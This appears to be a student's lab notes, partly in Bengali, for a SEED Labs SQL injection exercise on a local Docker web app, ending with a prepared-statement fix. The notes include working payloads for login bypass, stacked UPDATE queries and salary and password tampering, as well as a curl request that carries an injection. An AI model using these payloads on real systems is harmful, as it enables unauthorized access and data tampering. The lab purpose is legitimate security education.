@@ -1,0 +1,85 @@
+1.	First e /etc/hosts e change
+2.	docker build
+3.	docker start
+
+4.	sql i check -> task 1
+
+	dockps
+	docksh id_of_mysql
+	
+	mysql -u root -pdees
+	show databases;
+	use sqllab_users
+	show tables;
+	SELECT Name, EID, Salary FROM credential;
+	describe credential;
+	echo -n seedadmin | sha1sum
+	
+5.	task 2
+
+	inspect elements
+	then check php files
+	line -> 73 in php
+	
+	->	login: admin'#	-- 2.1
+	->	curl "http://www.seed-server.com/unsafe_home.php?username=admin%27%23&Password=" - 2.2
+	->	mysql query(); ekta sql run kore, multiple korte pare na
+	->	mysql multi_query(); diye kora jabe
+	
+	->	update php file
+	->	docker terminal e dhuke file path ber kora, ls diye diye, var/www/SQL_Injection/
+	->	now docker copy ( stop kora lage na )
+		docker cp image_www/Code/unsafe_home.php 8b447091b015:var/www/SQL_Injection/
+		docker cp local_path docker_id:docker_path
+	
+	->	admin'; UPDATE credential SET Name = 'Asif', Salary = '1000000' WHERE ID = 5; #
+		
+6.	task 3
+	->	Front end khali data niye dekhay
+	->	Back end edit kore
+	
+	3.1	modify salary for user alice:
+	->	unsafe_backend er line 46
+	->	Ami', Salary = '2	nickname e
+	
+	3.2	modify bosses salary
+	->	Fokinni', Salary = 1 WHERE Name = 'Boby' #
+	
+	3.3	password change with hash value
+	->	Fokinni', Password = sha1('khele_disi') WHERE Name = 'Boby' # nickname e
+
+
+7.	task 4
+	->	/image_www/code/defense/unsafe.php line 25
+	->	admin' # dile dhuke jacche
+	->	change code to this ->
+			$result = $conn->prepare("SELECT id, name, eid, salary, ssn
+						FROM credential
+						WHERE name= ? and Password= ?");
+			$result->bind_param("ss", $input_uname, $hashed_pwd);
+			$result->execute();
+			$result->bind_result($id, $name, $eid, $salary, $ssn);
+			$result->fetch();
+	->	copy file to docker
+	->	docker cp image_www/Code/defense/unsafe.php 8b447091b015:var/www/SQL_Injection/defense
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+	
+	
+	
